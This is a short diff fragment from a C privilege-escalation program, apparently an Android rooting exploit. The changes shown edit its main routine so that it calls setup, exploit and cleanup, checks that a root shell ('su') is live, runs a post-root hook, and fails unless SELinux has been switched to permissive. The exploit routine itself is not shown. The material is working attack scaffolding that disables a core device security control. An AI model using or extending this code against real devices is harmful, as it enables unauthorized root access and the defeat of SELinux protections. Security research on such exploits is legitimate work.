+        { "/dev/dfm6",  "ksud start: SUCCESS (optional; waiting for root completion)", -1 },
         { "/dev/dfme2", "ksud start: ERROR - ksud nonzero exit",             1 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
@@ -739,7 +1011,7 @@ int main(int argc, char **argv) {
     int s = setup();
     if (s != 0) return s;
     int rc = exploit();
-    cleanup();
+    if (cleanup() != 0 && rc == 0) rc = 4;
     if (rc == 0) {
         /* su is live now. Run the post-root hook as shell/app-domain root:
          * the umh/bootstrap domain (e.g. oplus_shell) cannot reach the
@@ -773,8 +1045,13 @@ int main(int argc, char **argv) {
                 if (en > 0)
                     printf("selinux enforce=%s (%s)\n", eb[0] == '0' ? "0" : "1",
                            eb[0] == '0' ? "permissive" : "enforcing");
+                if (en <= 0 || eb[0] != '0') {
+                    printf("verify: SELinux is not permissive\n");
+                    rc = 5;
+                }
             } else {
                 printf("selinux enforce: cannot read (%s)\n", strerror(errno));
+                rc = 5;
             }
         }
     }
